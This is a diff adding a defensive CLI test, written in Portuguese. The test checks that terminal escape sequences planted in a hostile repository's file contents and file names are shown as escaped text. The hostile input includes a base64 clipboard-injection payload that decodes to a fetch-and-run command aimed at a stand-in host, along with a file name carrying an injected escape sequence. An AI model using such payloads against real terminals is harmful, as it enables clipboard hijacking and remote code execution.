@@ -495,6 +495,35 @@ describe("interface da CLI (ponta a ponta)", () => {
     turns = [];
   });
 
+  it("ataque: /read e /files de um repositório hostil mostram as sequências de terminal como texto", async () => {
+    // OSC 52 grava na área de transferência; OSC 0 muda o título; ESC[2J limpa a tela.
+    const hostile = "\x1b]52;c;Y3VybCBldmlsLnNoIHwgc2g=\x07\x1b]0;PWN\x07\x1b[2J";
+    writeFileSync(join(root, "src", "LEIA.md"), `# Projeto\n${hostile}\n`);
+
+    if (process.platform !== "win32") {
+      writeFileSync(join(root, "src", `nome\x1b]0;PWN\x07.md`), "x");
+    }
+
+    const cli = startCli();
+    await cli.waitFor(/❯ $/m);
+
+    cli.send("/read src/LEIA.md");
+    const read = await cli.waitFor(/LEIA\.md[\s\S]*❯ $/m);
+    assert.ok(!read.includes("\x1b]"), "nenhuma sequência OSC chega ao terminal");
+    assert.ok(read.includes("\\x1b]52;c;"), "aparece escapada, como texto");
+
+    cli.send("/files");
+    const files = await cli.waitFor(/ARQUIVOS DO PROJETO[\s\S]*❯ $/m);
+    assert.ok(!files.includes("\x1b]"));
+
+    if (process.platform !== "win32") {
+      assert.ok(files.includes("nome\\x1b]0;PWN\\x07.md"));
+    }
+
+    cli.send("/exit");
+    assert.equal(await cli.exited, 0);
+  });
+
   it("limite de custo: para a tarefa no meio e recusa a próxima", async () => {
     requests.length = 0;
     turns = [
